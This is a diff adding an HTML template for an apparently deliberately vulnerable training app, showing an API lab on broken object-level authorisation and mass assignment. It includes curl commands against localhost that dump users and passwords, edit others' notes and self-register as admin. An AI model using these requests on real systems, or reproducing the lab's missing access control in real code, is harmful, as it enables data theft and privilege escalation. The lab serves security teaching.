@@ -1,0 +1,68 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}API Lab — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 12 + 13</div>
+  <h1>API VULNERABILITY LAB</h1>
+  <span class="vuln-badge">BOLA / BROKEN AUTH</span><span class="vuln-badge" style="margin-left:.5rem">MASS ASSIGNMENT</span>
+</div>
+<div class="alert alert-red">This app exposes a REST API with no authentication and no access control. All endpoints below are exploitable.</div>
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">Unauthenticated API Endpoints</span></div>
+    <div class="card-body">
+      <table>
+        <tr><th>Method</th><th>Endpoint</th><th>Vulnerability</th></tr>
+        <tr><td style="color:var(--green)">GET</td><td>/api/v1/users</td><td style="color:var(--red);font-size:.8rem">Dumps ALL users + passwords + PII</td></tr>
+        <tr><td style="color:var(--green)">GET</td><td>/api/v1/users/1</td><td style="color:var(--red);font-size:.8rem">No auth — reads any user</td></tr>
+        <tr><td style="color:var(--green)">GET</td><td>/api/v1/notes</td><td style="color:var(--red);font-size:.8rem">All notes incl. private</td></tr>
+        <tr><td style="color:var(--amber)">PUT</td><td>/api/v1/notes/1</td><td style="color:var(--red);font-size:.8rem">BOLA — modify any note</td></tr>
+        <tr><td style="color:var(--red)">DELETE</td><td>/api/v1/notes/1</td><td style="color:var(--red);font-size:.8rem">BOLA — delete any note</td></tr>
+        <tr><td style="color:var(--blue)">POST</td><td>/api/v1/register</td><td style="color:var(--red);font-size:.8rem">Mass assignment — set role=admin</td></tr>
+      </table>
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">Exploit with curl</span></div>
+    <div class="card-body">
+      <div class="code-block red" style="font-size:.77rem"># Dump all users (passwords in plaintext!)
+curl http://localhost:5000/api/v1/users
+
+# Read any user's PII without auth
+curl http://localhost:5000/api/v1/users/1
+
+# Read all private notes
+curl http://localhost:5000/api/v1/notes
+
+# BOLA: modify another user's note
+curl -X PUT http://localhost:5000/api/v1/notes/1 \
+  -H "Content-Type: application/json" \
+  -d '{"title":"OWNED","content":"Hacked by attacker"}'
+
+# Mass Assignment: register as admin
+curl -X POST http://localhost:5000/api/v1/register \
+  -H "Content-Type: application/json" \
+  -d '{"username":"evil","password":"evil123","role":"admin"}'
+
+# Verify admin role was set:
+curl http://localhost:5000/api/v1/users</div>
+    </div>
+  </div>
+</div>
+<div class="card">
+  <div class="card-header"><span class="card-title">Notes in DB (all accessible without auth)</span></div>
+  <div class="card-body">
+    <table>
+      <tr><th>ID</th><th>Title</th><th>Private?</th><th>Owner ID</th><th>API Link</th></tr>
+      {% for n in notes %}
+      <tr>
+        <td>{{ n.id }}</td><td>{{ n.title }}</td>
+        <td style="color:{% if n.is_private %}var(--red){% else %}var(--green){% endif %}">{{ 'YES' if n.is_private else 'no' }}</td>
+        <td>{{ n.user_id }}</td>
+        <td><a href="/api/v1/notes/{{ n.id }}" style="color:var(--amber);font-size:.8rem">/api/v1/notes/{{ n.id }}</a></td>
+      </tr>
+      {% endfor %}
+    </table>
+  </div>
+</div>
+{% endblock %}
